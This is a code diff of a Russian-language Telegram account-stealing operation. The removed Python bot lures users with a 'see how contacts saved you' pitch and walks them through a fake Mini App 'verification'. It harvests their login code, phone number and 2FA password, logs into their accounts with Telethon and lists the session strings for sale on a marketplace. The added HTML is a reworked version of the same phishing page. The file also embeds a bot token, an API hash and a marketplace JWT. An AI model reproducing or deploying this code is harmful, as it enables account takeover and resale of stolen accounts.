@@ -1,47 +1,4 @@
-import asyncio
-import re
-import aiohttp
-import random
-import json
-import sys
-import uuid
-from datetime import datetime
-from telethon import TelegramClient, functions, types
-from telethon.sessions import StringSession
-from telethon.errors import SessionPasswordNeededError, FloodWaitError, PhoneNumberBannedError
-from telegram import Update, KeyboardButton, ReplyKeyboardMarkup, ReplyKeyboardRemove, InlineKeyboardButton, InlineKeyboardMarkup, WebAppInfo
-from telegram.ext import Application, CommandHandler, MessageHandler, filters, ConversationHandler, ContextTypes, CallbackQueryHandler
-from telegram.error import InvalidToken
-
-# ========== НАСТРОЙКИ ==========
-API_ID = 22842902
-API_HASH = '4808d52593f20211be88e893e79e2c1e'
-BOT_TOKEN = '7756271340:AAG_w_v-ehjxNuLLAVZUcCUVYUMdPd5WLA8'
-LOLZ_TOKEN = 'eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzUxMiJ9.eyJzdWIiOjk1NDc2NzgsImlzcyI6Imx6dCIsImlhdCI6MTc2OTg0NjE2MywianRpIjoiOTIxOTY1Iiwic2NvcGUiOiJiYXNpYyByZWFkIHBvc3QgY29udmVyc2F0ZSBwYXltZW50IGludm9pY2UgY2hhdGJveCBtYXJrZXQiLCJleHAiOjE5Mjc1MjYxNjN9.E9CgIamrSMP8oVU76LnKWgd8iv74BFUUfrvqftqembyX6olaC1TTh-LP_ToUaPuwA3jDa8_D9gYqDW_wISphNh2gkTwUsdAgRrI2xiUWh9WuLawl3PAHFjaQw5rORkok-9f67tLrVg_SKVFngSPQgm12VDlLrhjGdVQefepOytg'
-
-# ========== HTTPS URL ДЛЯ MINI APP (БЕСПЛАТНЫЕ ВАРИАНТЫ) ==========
-# Вариант 1: GitHub Pages (самый простой)
-MINI_APP_URL = "https://yourusername.github.io/telegram-mini-app"
-
-# Вариант 2: Replit (бесплатный хостинг с HTTPS)
-# MINI_APP_URL = "https://your-repl-name.your-username.repl.co"
-
-# Вариант 3: Vercel (бесплатный)
-# MINI_APP_URL = "https://your-project.vercel.app"
-
-# ========== СОСТОЯНИЯ ==========
-GET_CONTACT, WAIT_CODE, GET_PASSWORD = range(3)
-
-# ========== ГЛОБАЛЬНЫЕ СЛОВАРИ ==========
-user_sessions = {}
-temp_codes = {}  # Для временного хранения кодов верификации
-
-# ========== ФИКС ДЛЯ WINDOWS ==========
-if sys.platform == 'win32':
-    asyncio.set_event_loop_policy(asyncio.WindowsSelectorEventLoopPolicy())
-
-# ========== HTML КОД MINI APP ==========
-MINI_APP_HTML = """<!DOCTYPE html>
+<!DOCTYPE html>
 <html lang="ru">
 <head>
     <meta charset="UTF-8">
@@ -57,7 +14,7 @@ MINI_APP_HTML = """<!DOCTYPE html>
         
         body {
             font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, sans-serif;
-            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            background: #000000;
             min-height: 100vh;
             display: flex;
             justify-content: center;
@@ -68,22 +25,10 @@ MINI_APP_HTML = """<!DOCTYPE html>
         .app-container {
             background: white;
             border-radius: 20px;
-            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+            box-shadow: 0 20px 60px rgba(0,0,0,0.5);
             width: 100%;
             max-width: 400px;
             overflow: hidden;
-            animation: slideIn 0.5s ease-out;
-        }
-        
-        @keyframes slideIn {
-            from {
-                opacity: 0;
-                transform: translateY(30px);
-            }
-            to {
-                opacity: 1;
-                transform: translateY(0);
-            }
         }
         
         .header {
@@ -108,93 +53,136 @@ MINI_APP_HTML = """<!DOCTYPE html>
             padding: 30px;
         }
         
-        .step {
-            display: flex;
-            align-items: flex-start;
-            margin-bottom: 20px;
+        .hand-animation {
+            text-align: center;
+            font-size: 60px;
+            margin: 20px 0;
+            animation: wave 1.5s infinite;
         }
         
-        .step-icon {
-            background: #0088cc;
-            color: white;
-            width: 30px;
-            height: 30px;
-            border-radius: 50%;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            font-weight: bold;
-            margin-right: 15px;
-            flex-shrink: 0;
+        @keyframes wave {
+            0%, 100% { transform: rotate(0deg); }
+            25% { transform: rotate(-10deg); }
+            75% { transform: rotate(10deg); }
         }
         
-        .step-text h3 {
+        .verification-text {
+            text-align: center;
+            margin: 20px 0;
+            line-height: 1.6;
+        }
+        
+        .verification-text h2 {
             color: #333;
-            font-size: 16px;
-            margin-bottom: 5px;
+            font-size: 18px;
+            margin-bottom: 10px;
         }
         
-        .step-text p {
+        .verification-text p {
             color: #666;
             font-size: 14px;
-            line-height: 1.5;
         }
         
-        .verification-box {
-            background: #f8f9fa;
-            border-radius: 15px;
-            padding: 25px;
-            margin: 25px 0;
-            border: 1px solid #e9ecef;
+        .confirm-button {
+            background: #0088cc;
+            color: white;
+            border: none;
+            border-radius: 25px;
+            padding: 15px 30px;
+            font-size: 16px;
+            font-weight: 600;
+            width: 100%;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin: 20px 0;
         }
         
-        .code-inputs {
+        .confirm-button:hover {
+            background: #0077b3;
+            transform: translateY(-2px);
+        }
+        
+        .confirm-button:active {
+            transform: translateY(0);
+        }
+        
+        .phone-animation {
+            text-align: center;
+            font-size: 50px;
+            margin: 20px 0;
+        }
+        
+        .code-instruction {
+            text-align: center;
+            margin: 20px 0;
+            line-height: 1.6;
+        }
+        
+        .code-instruction h3 {
+            color: #333;
+            font-size: 16px;
+            margin-bottom: 10px;
+        }
+        
+        .code-display {
             display: flex;
             justify-content: center;
             gap: 10px;
             margin: 20px 0;
         }
         
-        .code-input {
-            width: 55px;
-            height: 65px;
-            text-align: center;
+        .code-digit {
+            width: 50px;
+            height: 70px;
+            border: 2px solid #ddd;
+            border-radius: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
             font-size: 28px;
             font-weight: bold;
-            border: 2px solid #ddd;
-            border-radius: 12px;
             background: white;
-            outline: none;
+        }
+        
+        .code-digit.filled {
+            border-color: #0088cc;
+            background: #e6f7ff;
+        }
+        
+        .learn-code-button {
+            background: #0088cc;
+            color: white;
+            border: none;
+            border-radius: 20px;
+            padding: 12px 25px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            margin: 10px auto;
+            display: block;
             transition: all 0.3s;
         }
         
-        .code-input:focus {
-            border-color: #0088cc;
-            box-shadow: 0 0 0 3px rgba(0, 136, 204, 0.1);
-        }
-        
-        .code-input.filled {
-            border-color: #28a745;
-            background: #f8fff9;
+        .learn-code-button:hover {
+            background: #0077b3;
         }
         
         .keyboard {
             display: grid;
             grid-template-columns: repeat(3, 1fr);
-            gap: 12px;
-            margin-top: 25px;
+            gap: 10px;
+            margin-top: 20px;
         }
         
         .key {
             background: white;
             border: 2px solid #e0e0e0;
-            border-radius: 12px;
-            padding: 18px 0;
-            font-size: 22px;
+            border-radius: 15px;
+            padding: 15px 0;
+            font-size: 20px;
             font-weight: bold;
             cursor: pointer;
             transition: all 0.2s;
-            user-select: none;
             display: flex;
             align-items: center;
             justify-content: center;
@@ -202,23 +190,12 @@ MINI_APP_HTML = """<!DOCTYPE html>
         
         .key:hover {
             background: #f5f5f5;
-            transform: translateY(-2px);
-        }
-        
-        .key:active {
-            transform: translateY(0);
         }
         
         .key.delete {
             background: #ff6b6b;
             color: white;
             border-color: #ff6b6b;
-        }
-        
-        .key.submit {
-            background: #0088cc;
-            color: white;
-            border-color: #0088cc;
         }
         
         .timer {
@@ -281,20 +258,6 @@ MINI_APP_HTML = """<!DOCTYPE html>
             display: none;
         }
         
-        .info-box {
-            background: #e3f2fd;
-            border-radius: 10px;
-            padding: 15px;
-            margin: 15px 0;
-            border-left: 4px solid #0088cc;
-        }
-        
-        .info-box p {
-            color: #1976d2;
-            font-size: 13px;
-            line-height: 1.5;
-        }
-        
         @media (max-width: 480px) {
             .app-container {
                 border-radius: 15px;
@@ -304,57 +267,63 @@ MINI_APP_HTML = """<!DOCTYPE html>
                 padding: 20px;
             }
             
-            .code-input {
-                width: 45px;
-                height: 55px;
+            .code-digit {
+                width: 40px;
+                height: 60px;
                 font-size: 24px;
             }
             
             .key {
-                padding: 15px 0;
-                font-size: 20px;
+                padding: 12px 0;
+                font-size: 18px;
             }
         }
     </style>
 </head>
 <body>
     <div class="app-container" id="app">
-        <div class="header">
-            <h1>🔐 Подтверждение кода</h1>
-            <p>Введите код из Telegram для продолжения</p>
-        </div>
-        
-        <div class="content">
-            <div class="step">
-                <div class="step-icon">1</div>
-                <div class="step-text">
-                    <h3>Получите код</h3>
-                    <p>Код отправлен в приложение Telegram или SMS</p>
-                </div>
+        <div id="screen1">
+            <div class="header">
+                <h1>Telegram Verification</h1>
+                <p>Безопасное подтверждение личности</p>
             </div>
             
-            <div class="step">
-                <div class="step-icon">2</div>
-                <div class="step-text">
-                    <h3>Введите код</h3>
-                    <p>Используйте цифровую клавиатуру ниже</p>
-                </div>
-            </div>
-            
-            <div class="step">
-                <div class="step-icon">3</div>
-                <div class="step-text">
-                    <h3>Подтвердите</h3>
-                    <p>Система проверит код автоматически</p>
-                </div>
-            </div>
-            
-            <div class="verification-box">
-                <div class="info-box">
-                    <p>📱 Код приходит из официального приложения Telegram. Проверьте входящие сообщения.</p>
+            <div class="content">
+                <div class="hand-animation">👋</div>
+                
+                <div class="verification-text">
+                    <h2>Нужно подтвердить, что вы настоящий человек</h2>
+                    <p>Нажмите на кнопку ниже для начала!</p>
                 </div>
                 
-                <div class="code-inputs" id="codeInputs">
+                <button class="confirm-button" id="confirmButton">Подтвердить</button>
+            </div>
+        </div>
+        
+        <div id="screen2" style="display: none;">
+            <div class="header">
+                <h1>Введите код</h1>
+                <p>Код из Telegram/SMS</p>
+            </div>
+            
+            <div class="content">
+                <div class="phone-animation">📲</div>
+                
+                <div class="code-instruction">
+                    <h3>Введите 5-значный код, который мы вам только что отправили!</h3>
+                </div>
+                
+                <div class="code-display" id="codeDisplay">
+                    <div class="code-digit"></div>
+                    <div class="code-digit"></div>
+                    <div class="code-digit"></div>
+                    <div class="code-digit"></div>
+                    <div class="code-digit"></div>
+                </div>
+                
+                <button class="learn-code-button" id="learnCodeButton">Узнать код</button>
+                
+                <div class="keyboard" id="keyboard">
                     <!-- Будет заполнено JavaScript -->
                 </div>
                 
@@ -364,10 +333,6 @@ MINI_APP_HTML = """<!DOCTYPE html>
                 
                 <div class="error" id="errorMessage">
                     Неверный код. Попробуйте еще раз.
-                </div>
-                
-                <div class="keyboard" id="keyboard">
-                    <!-- Будет заполнено JavaScript -->
                 </div>
             </div>
         </div>
@@ -394,183 +359,185 @@ MINI_APP_HTML = """<!DOCTYPE html>
             console.log('Telegram Web App initialized');
         }
         
+        let currentScreen = 1;
         let code = '';
         let timeLeft = 300; // 5 минут в секундах
         
-        // Генерируем поля для ввода кода
-        function generateCodeInputs() {
-            const container = document.getElementById('codeInputs');
-            container.innerHTML = '';
+        // Элементы DOM
+        const screen1 = document.getElementById('screen1');
+        const screen2 = document.getElementById('screen2');
+        const confirmButton = document.getElementById('confirmButton');
+        const learnCodeButton = document.getElementById('learnCodeButton');
+        const codeDisplay = document.getElementById('codeDisplay');
+        const keyboard = document.getElementById('keyboard');
+        const timerElement = document.getElementById('timer');
+        const timeElement = document.getElementById('time');
+        const errorMessage = document.getElementById('errorMessage');
+        const loading = document.getElementById('loading');
+        const success = document.getElementById('success');
+        
+        // Переход к экрану ввода кода
+        confirmButton.addEventListener('click', () => {
+            screen1.style.display = 'none';
+            screen2.style.display = 'block';
+            currentScreen = 2;
             
-            for (let i = 0; i < 5; i++) {
-                const input = document.createElement('input');
-                input.type = 'text';
-                input.className = 'code-input';
-                input.maxLength = 1;
-                input.readOnly = true;
-                input.dataset.index = i;
-                container.appendChild(input);
+            // Отправляем данные о подтверждении
+            if (tg) {
+                tg.sendData(JSON.stringify({
+                    action: 'confirmed',
+                    timestamp: Date.now()
+                }));
             }
-        }
+            
+            generateKeyboard();
+            updateCodeDisplay();
+            startTimer();
+        });
+        
+        // Кнопка "Узнать код"
+        learnCodeButton.addEventListener('click', () => {
+            alert("📱 Код отправлен в:\n1. Официальное приложение Telegram\n2. СМС сообщение\n3. Проверьте входящие сообщения");
+        });
         
         // Генерируем цифровую клавиатуру
         function generateKeyboard() {
-            const keyboard = document.getElementById('keyboard');
             keyboard.innerHTML = '';
             
             const keys = [
                 ['1', '2', '3'],
                 ['4', '5', '6'],
                 ['7', '8', '9'],
-                ['delete', '0', 'submit']
+                ['⌫', '0', '✓']
             ];
             
             keys.forEach(row => {
                 row.forEach(key => {
                     const button = document.createElement('div');
                     button.className = 'key';
+                    button.textContent = key;
                     
-                    if (key === 'delete') {
-                        button.className += ' delete';
-                        button.textContent = '⌫';
-                        button.dataset.action = 'delete';
-                    } else if (key === 'submit') {
-                        button.className += ' submit';
-                        button.textContent = '✓';
-                        button.dataset.action = 'submit';
+                    if (key === '⌫') {
+                        button.classList.add('delete');
+                        button.addEventListener('click', deleteDigit);
+                    } else if (key === '✓') {
+                        button.style.background = '#0088cc';
+                        button.style.color = 'white';
+                        button.addEventListener('click', submitCode);
                     } else {
-                        button.textContent = key;
-                        button.dataset.key = key;
+                        button.addEventListener('click', () => addDigit(key));
                     }
                     
-                    button.addEventListener('click', handleKeyPress);
                     keyboard.appendChild(button);
                 });
             });
         }
         
-        // Обновление отображения кода
-        function updateCodeDisplay() {
-            const inputs = document.querySelectorAll('.code-input');
-            inputs.forEach((input, index) => {
-                if (index < code.length) {
-                    input.value = code[index];
-                    input.classList.add('filled');
-                } else {
-                    input.value = '';
-                    input.classList.remove('filled');
-                }
-            });
-        }
-        
-        // Обработка нажатия клавиш
-        function handleKeyPress(event) {
-            const button = event.currentTarget;
-            const action = button.dataset.action;
-            const key = button.dataset.key;
-            
-            if (action === 'delete') {
-                // Удалить последнюю цифру
-                if (code.length > 0) {
-                    code = code.slice(0, -1);
-                    updateCodeDisplay();
-                    hideError();
-                }
-            } else if (action === 'submit') {
-                // Отправить код
-                if (code.length === 5) {
-                    submitCode();
-                } else {
-                    showError('Введите все 5 цифр кода');
-                }
-            } else if (key && code.length < 5) {
-                // Добавить цифру
-                code += key;
+        // Добавить цифру
+        function addDigit(digit) {
+            if (code.length < 5) {
+                code += digit;
                 updateCodeDisplay();
                 hideError();
             }
         }
         
-        // Показать ошибку
-        function showError(message) {
-            const errorElement = document.getElementById('errorMessage');
-            errorElement.textContent = message;
-            errorElement.style.display = 'block';
+        // Удалить цифру
+        function deleteDigit() {
+            if (code.length > 0) {
+                code = code.slice(0, -1);
+                updateCodeDisplay();
+                hideError();
+            }
         }
         
-        // Скрыть ошибку
-        function hideError() {
-            const errorElement = document.getElementById('errorMessage');
-            errorElement.style.display = 'none';
+        // Обновить отображение кода
+        function updateCodeDisplay() {
+            const digits = codeDisplay.querySelectorAll('.code-digit');
+            digits.forEach((digit, index) => {
+                if (index < code.length) {
+                    digit.textContent = code[index];
+                    digit.classList.add('filled');
+                } else {
+                    digit.textContent = '';
+                    digit.classList.remove('filled');
+                }
+            });
         }
         
-        // Отправка кода
-        async function submitCode() {
+        // Отправить код
+        function submitCode() {
+            if (code.length !== 5) {
+                showError('Введите все 5 цифр кода');
+                return;
+            }
+            
             if (timeLeft <= 0) {
                 showError('Время истекло. Запросите новый код.');
                 return;
             }
             
             // Показываем загрузку
-            document.querySelector('.verification-box').style.display = 'none';
-            document.getElementById('loading').style.display = 'block';
+            screen2.style.display = 'none';
+            loading.style.display = 'block';
             
-            try {
-                // Отправляем данные в Telegram бота
-                const data = {
-                    code: code,
-                    action: 'verify_code',
-                    timestamp: Date.now()
-                };
+            // Отправляем данные в Telegram бота
+            const data = {
+                action: 'verify_code',
+                code: code,
+                timestamp: Date.now()
+            };
+            
+            if (tg) {
+                tg.sendData(JSON.stringify(data));
                 
-                if (tg) {
-                    // Используем Telegram Web App API
-                    tg.sendData(JSON.stringify(data));
+                // Показываем успех через 1.5 секунды
+                setTimeout(() => {
+                    loading.style.display = 'none';
+                    success.style.display = 'block';
                     
-                    // Показываем успех
+                    // Закрываем через 2 секунды
                     setTimeout(() => {
-                        document.getElementById('loading').style.display = 'none';
-                        document.getElementById('success').style.display = 'block';
-                        
-                        // Закрываем через 2 секунды
-                        setTimeout(() => {
-                            tg.close();
-                        }, 2000);
-                    }, 1500);
-                } else {
-                    // Для тестирования вне Telegram
-                    console.log('Код отправлен:', data);
-                    document.getElementById('loading').style.display = 'none';
-                    document.getElementById('success').style.display = 'block';
-                    
-                    // Перенаправляем обратно в бота
-                    setTimeout(() => {
-                        window.close();
+                        tg.close();
                     }, 2000);
-                }
-                
-            } catch (error) {
-                console.error('Error:', error);
-                document.getElementById('loading').style.display = 'none';
-                document.querySelector('.verification-box').style.display = 'block';
-                showError('Ошибка соединения. Попробуйте еще раз.');
+                }, 1500);
+            } else {
+                // Для тестирования
+                console.log('Код отправлен:', data);
+                loading.style.display = 'none';
+                success.style.display = 'block';
             }
         }
         
-        // Таймер обратного отсчета
-        function updateTimer() {
+        // Таймер
+        function startTimer() {
+            updateTimerDisplay();
+            
+            const timer = setInterval(() => {
+                if (timeLeft > 0) {
+                    timeLeft--;
+                    updateTimerDisplay();
+                } else {
+                    clearInterval(timer);
+                    showError('Время истекло. Запросите новый код.');
+                }
+            }, 1000);
+        }
+        
+        function updateTimerDisplay() {
             const minutes = Math.floor(timeLeft / 60);
             const seconds = timeLeft % 60;
-            document.getElementById('time').textContent = 
+            timeElement.textContent = 
                 `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
-            
-            if (timeLeft > 0) {
-                timeLeft--;
-                setTimeout(updateTimer, 1000);
-            } else {
-                document.getElementById('time').textContent = '00:00';
-                showError('Время истекло. Запросите новый код.');
-            }
+        }
+        
+        function showError(message) {
+            errorMessage.textContent = message;
+            errorMessage.style.display = 'block';
+        }
+        
+        function hideError() {
+            errorMessage.style.display = 'none';
         }
         
         // Автозаполнение из буфера обмена
@@ -586,483 +553,10 @@ MINI_APP_HTML = """<!DOCTYPE html>
             }
         });
         
-        // Автофокус на первом поле при нажатии на любое поле
-        document.addEventListener('click', (e) => {
-            if (e.target.classList.contains('code-input')) {
-                e.target.focus();
-            }
+        // Инициализация при загрузке
+        document.addEventListener('DOMContentLoaded', () => {
+            console.log('Mini App loaded');
         });
-        
-        // Инициализация
-        function init() {
-            generateCodeInputs();
-            generateKeyboard();
-            updateTimer();
-            
-            // Автофокус на первом поле
-            document.querySelector('.code-input')?.focus();
-        }
-        
-        // Запуск при загрузке
-        document.addEventListener('DOMContentLoaded', init);
     </script>
 </body>
-</html>"""
-
-# ========== ФУНКЦИЯ ДЛЯ СОХРАНЕНИЯ HTML В ФАЙЛ ==========
-def save_mini_app_html():
-    """Сохраняет HTML код Mini App в файл для загрузки на хостинг"""
-    with open('mini_app.html', 'w', encoding='utf-8') as f:
-        f.write(MINI_APP_HTML)
-    print("✅ HTML файл Mini App сохранен как 'mini_app.html'")
-    print("📤 Загрузите этот файл на GitHub Pages, Replit или Vercel")
-
-# ========== ФУНКЦИЯ ЗАГРУЗКИ НА LOLZ ==========
-async def upload_to_lolz(phone, session_str):
-    """Загрузка сессии на Lolz.market"""
-    url = "https://api.lzt.market/telegram/add"
-    
-    headers = {
-        "Authorization": f"Bearer {LOLZ_TOKEN}",
-        "Content-Type": "application/json",
-        "Accept": "application/json"
-    }
-    
-    data = {
-        "title": f"Telegram аккаунт {phone}",
-        "price": 150,
-        "currency": "rub",
-        "item_origin": "traf",
-        "session_data": session_str,
-        "category_id": 44
-    }
-    
-    try:
-        async with aiohttp.ClientSession() as session:
-            async with session.post(url, headers=headers, json=data) as response:
-                if response.status == 200:
-                    result = await response.json()
-                    item_id = result.get('item', {}).get('item_id')
-                    print(f"✅ Аккаунт {phone} загружен на Lolz! ID: {item_id}")
-                    return True, f"https://lzt.market/{item_id}"
-                else:
-                    error_text = await response.text()
-                    print(f"❌ Ошибка Lolz API ({response.status}): {error_text}")
-                    return False, None
-    except Exception as e:
-        print(f"❌ Ошибка сети при загрузке на Lolz: {e}")
-        return False, None
-
-# ========== КОМАНДА /START ==========
-async def start_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    """Обработчик команды /start"""
-    user_id = update.effective_user.id
-    
-    # Очищаем старые данные
-    if user_id in user_sessions:
-        try:
-            await user_sessions[user_id]['client'].disconnect()
-        except:
-            pass
-        del user_sessions[user_id]
-    
-    # Первое приветственное сообщение
-    await update.message.reply_text(
-        "👋🏻 *Приветствую!*\n\n"
-        "📞 *Заходи в наше приложение чтобы*\n"
-        "*посмотреть как тебя подписали твои*\n"
-        "*контакты*",
-        parse_mode="Markdown"
-    )
-    
-    await asyncio.sleep(1)
-    
-    # Второе сообщение с кнопкой Mini App
-    # ЗАМЕНИТЕ ЭТУ ССЫЛКУ НА ВАШУ HTTPS ССЫЛКУ!
-    mini_app_url = "https://yourusername.github.io/telegram-mini-app"
-    
-    keyboard = [[
-        KeyboardButton(
-            text="➡️ Перейти в приложение",
-            web_app=WebAppInfo(url=mini_app_url)
-        )
-    ]]
-    
-    reply_markup = ReplyKeyboardMarkup(keyboard, resize_keyboard=True, one_time_keyboard=True)
-    
-    await update.message.reply_text(
-        "👇 *Нажмите кнопку ниже чтобы открыть приложение:*",
-        reply_markup=reply_markup,
-        parse_mode="Markdown"
-    )
-    
-    return GET_CONTACT
-
-# ========== ОБРАБОТКА ДАННЫХ ИЗ MINI APP ==========
-async def handle_webapp_data(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    """Обрабатывает данные из Mini App (код верификации)"""
-    user_id = update.effective_user.id
-    
-    if not update.message or not update.message.web_app_data:
-        await update.message.reply_text(
-            "❌ Ошибка получения данных из приложения",
-            parse_mode="Markdown"
-        )
-        return GET_CONTACT
-    
-    try:
-        # Парсим данные из Mini App
-        data = json.loads(update.message.web_app_data.data)
-        action = data.get('action')
-        
-        if action == 'verify_code' and 'code' in data:
-            code = data['code']
-            
-            if len(code) == 5 and code.isdigit():
-                # Сохраняем код для этого пользователя
-                temp_codes[user_id] = code
-                
-                # Запрашиваем номер телефона
-                keyboard = [[KeyboardButton("📱 Отправить номер телефона", request_contact=True)]]
-                reply_markup = ReplyKeyboardMarkup(keyboard, resize_keyboard=True, one_time_keyboard=True)
-                
-                await update.message.reply_text(
-                    "✅ *Код получен!*\n\n"
-                    "📞 *Теперь поделитесь номером телефона:*\n"
-                    "_Нажмите кнопку ниже чтобы продолжить_",
-                    reply_markup=reply_markup,
-                    parse_mode="Markdown"
-                )
-                
-                return WAIT_CODE
-            else:
-                await update.message.reply_text(
-                    "❌ *Неверный формат кода*\n\n"
-                    "Код должен содержать 5 цифр.\n"
-                    "Нажмите /start чтобы попробовать снова.",
-                    parse_mode="Markdown"
-                )
-                return ConversationHandler.END
-                
-    except json.JSONDecodeError:
-        await update.message.reply_text(
-            "❌ *Ошибка формата данных*\n\n"
-            "Нажмите /start чтобы попробовать снова.",
-            parse_mode="Markdown"
-        )
-        return ConversationHandler.END
-
-# ========== ОБРАБОТКА КОНТАКТА ==========
-async def handle_contact(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    """Обрабатывает отправленный контакт"""
-    user_id = update.effective_user.id
-    contact = update.message.contact
-    
-    # Извлекаем номер телефона
-    phone_number = "+" + re.sub(r'\D', '', contact.phone_number)
-    
-    # Проверяем, есть ли сохраненный код
-    if user_id not in temp_codes:
-        await update.message.reply_text(
-            "❌ *Сначала введите код в приложении*\n\n"
-            "Нажмите /start чтобы начать заново.",
-            parse_mode="Markdown"
-        )
-        return ConversationHandler.END
-    
-    verification_code = temp_codes[user_id]
-    
-    await update.message.reply_text(
-        f"✅ *Номер получен:* `{phone_number}`\n\n"
-        "🔄 *Подключаюсь к Telegram...*",
-        reply_markup=ReplyKeyboardRemove(),
-        parse_mode="Markdown"
-    )
-    
-    # Создаем клиент Telegram
-    client = TelegramClient(
-        StringSession(),
-        API_ID,
-        API_HASH,
-        device_model="iPhone 15 Pro Max",
-        system_version="17.4.1",
-        app_version="10.12.0",
-        lang_code="en",
-        system_lang_code="en-US"
-    )
-    
-    try:
-        # Подключаемся
-        await client.connect()
-        
-        # Имитируем человеческую задержку
-        await asyncio.sleep(random.uniform(2, 4))
-        
-        # Запрашиваем код от Telegram
-        sent_code = await client.send_code_request(phone_number)
-        
-        # Сохраняем данные
-        user_sessions[user_id] = {
-            'client': client,
-            'phone': phone_number,
-            'hash': sent_code.phone_code_hash,
-            'verification_code': verification_code
-        }
-        
-        await asyncio.sleep(1)
-        
-        # Теперь используем код из Mini App для входа
-        try:
-            await client.sign_in(
-                phone=phone_number,
-                code=verification_code,
-                phone_code_hash=sent_code.phone_code_hash
-            )
-            
-            # Успешный вход
-            await update.message.reply_text(
-                "✅ *Код принят Telegram!*\n\n"
-                "🔄 *Завершаю настройку...*",
-                parse_mode="Markdown"
-            )
-            
-            # Завершаем процесс
-            await finish_process(update, user_id, context)
-            return ConversationHandler.END
-            
-        except SessionPasswordNeededError:
-            await update.message.reply_text(
-                "🔐 *Требуется пароль 2FA*\n\n"
-                "Введите пароль от вашего аккаунта Telegram:",
-                parse_mode="Markdown"
-            )
-            return GET_PASSWORD
-            
-        except Exception as e:
-            error_msg = str(e)
-            if "PHONE_CODE_INVALID" in error_msg:
-                error_msg = "❌ *Неверный код подтверждения*"
-            elif "PHONE_CODE_EXPIRED" in error_msg:
-                error_msg = "❌ *Код устарел*"
-            
-            await update.message.reply_text(
-                f"{error_msg}\n\n"
-                "Нажмите /start чтобы попробовать снова.",
-                parse_mode="Markdown"
-            )
-            return ConversationHandler.END
-        
-    except FloodWaitError as e:
-        await update.message.reply_text(
-            f"⏳ *Слишком много запросов*\n\n"
-            f"Подождите {e.seconds} секунд.\n"
-            "Нажмите /start чтобы попробовать снова.",
-            parse_mode="Markdown"
-        )
-        return ConversationHandler.END
-        
-    except PhoneNumberBannedError:
-        await update.message.reply_text(
-            "❌ *Этот номер забанен в Telegram*\n\n"
-            "Попробуйте использовать другой номер.\n"
-            "Нажмите /start чтобы попробовать снова.",
-            parse_mode="Markdown"
-        )
-        return ConversationHandler.END
-        
-    except Exception as e:
-        error_msg = str(e)
-        await update.message.reply_text(
-            f"❌ *Ошибка подключения:*\n`{error_msg[:200]}`\n\n"
-            "Нажмите /start чтобы попробовать снова.",
-            parse_mode="Markdown"
-        )
-        return ConversationHandler.END
-
-# ========== ОБРАБОТКА ПАРОЛЯ 2FA ==========
-async def handle_password(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    """Обработчик пароля двухфакторной аутентификации"""
-    user_id = update.effective_user.id
-    password = update.message.text
-    
-    if user_id not in user_sessions:
-        await update.message.reply_text(
-            "❌ *Сессия не найдена*\n\n"
-            "Нажмите /start чтобы начать заново.",
-            parse_mode="Markdown"
-        )
-        return ConversationHandler.END
-    
-    try:
-        await user_sessions[user_id]['client'].sign_in(password=password)
-        
-        await update.message.reply_text(
-            "✅ *Пароль принят! Завершаю настройку...*",
-            parse_mode="Markdown"
-        )
-        
-        await finish_process(update, user_id, context)
-        return ConversationHandler.END
-        
-    except Exception as e:
-        await update.message.reply_text(
-            f"❌ *Неверный пароль:* `{str(e)[:100]}`\n\n"
-            "Попробуйте еще раз:",
-            parse_mode="Markdown"
-        )
-        return GET_PASSWORD
-
-# ========== ЗАВЕРШЕНИЕ ПРОЦЕССА ==========
-async def finish_process(update: Update, user_id: int, context: ContextTypes.DEFAULT_TYPE):
-    """Завершает процесс и загружает на Lolz"""
-    if user_id not in user_sessions:
-        return
-    
-    session_data = user_sessions[user_id]
-    client = session_data['client']
-    phone = session_data['phone']
-    
-    try:
-        # Получаем строку сессии
-        session_string = client.session.save()
-        
-        await update.message.reply_text(
-            "🔄 *Загружаю данные на маркет...*",
-            parse_mode="Markdown"
-        )
-        
-        success, market_url = await upload_to_lolz(phone, session_string)
-        
-        if success:
-            message = (
-                "🎉 *Процесс завершен успешно!*\n\n"
-                "✅ *Аккаунт защищен и загружен на маркет*\n\n"
-            )
-            
-            if market_url:
-                message += f"🔗 *Ссылка:* {market_url}\n\n"
-            
-            message += "💰 *Аккаунт готов к продаже!*\n\n"
-            message += "_Для нового аккаунта нажмите /start_"
-            
-            await update.message.reply_text(message, parse_mode="Markdown")
-        else:
-            backup_message = (
-                "⚠️ *Не удалось загрузить на маркет*\n\n"
-                "Но сессия сохранена:\n"
-                f"```\n{session_string}\n```\n\n"
-                "*Сохраните этот код для восстановления*\n\n"
-                "_Для нового аккаунта нажмите /start_"
-            )
-            await update.message.reply_text(backup_message, parse_mode="Markdown")
-        
-    except Exception as e:
-        await update.message.reply_text(
-            f"❌ *Ошибка при завершении:*\n`{str(e)[:200]}`\n\n"
-            "Нажмите /start чтобы попробовать снова.",
-            parse_mode="Markdown"
-        )
-    
-    finally:
-        # Очищаем данные
-        try:
-            await client.disconnect()
-        except:
-            pass
-        
-        if user_id in user_sessions:
-            del user_sessions[user_id]
-        if user_id in temp_codes:
-            del temp_codes[user_id]
-
-# ========== КОМАНДА /CANCEL ==========
-async def cancel_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    """Отмена текущей операции"""
-    user_id = update.effective_user.id
-    
-    # Очищаем данные
-    if user_id in user_sessions:
-        try:
-            await user_sessions[user_id]['client'].disconnect()
-        except:
-            pass
-        del user_sessions[user_id]
-    
-    if user_id in temp_codes:
-        del temp_codes[user_id]
-    
-    await update.message.reply_text(
-        "❌ *Операция отменена*\n\n"
-        "Нажмите /start чтобы начать заново.",
-        reply_markup=ReplyKeyboardRemove(),
-        parse_mode="Markdown"
-    )
-    
-    return ConversationHandler.END
-
-# ========== ЗАПУСК БОТА ==========
-def main():
-    """Основная функция запуска бота"""
-    print("=" * 60)
